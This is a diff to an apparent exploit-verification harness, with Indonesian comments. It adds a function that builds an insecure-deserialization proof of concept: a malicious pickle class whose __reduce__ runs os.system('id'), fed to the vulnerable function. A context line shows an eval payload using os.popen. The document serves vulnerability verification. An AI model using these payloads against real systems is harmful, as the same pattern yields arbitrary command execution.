@@ -107,6 +107,25 @@ def build_eval_poc(vuln_src, func_name, payload="__import__('os').popen('id').re
     ) % (func_name, payload)
 
 
+def build_deser_poc(vuln_src, func_name, payload="__PICKLE_ID__"):
+    """insecure-deserialization: kirim pickle JAHAT yg saat di-loads micu os.system('id').
+    Payload PEMBUKTIAN ditentukan HARNESS (non-destruktif: cuma 'id'), BUKAN dari LLM.
+    Artefak = uid= (perintah jalan saat unpickle). Diverifikasi sbg kelas cmdi."""
+    return (
+        vuln_src.rstrip() + "\n"
+        "import pickle, os\n"
+        "class _E:\n"
+        "    def __reduce__(self):\n"
+        "        return (os.system, ('id',))\n"
+        "_mal = pickle.dumps(_E())\n"
+        "try:\n"
+        "    _r = %s(_mal)\n"
+        "    print('POC_DESER_OUT:', str(_r)[:200])\n"
+        "except Exception as _e:\n"
+        "    print('POC_EXC:', type(_e).__name__, _e)\n"
+    ) % func_name
+
+
 # ---- verifikasi artefak (anti-FP KETAT, sama filosofi _custom_exploit_evidence web) ----
 import re
 
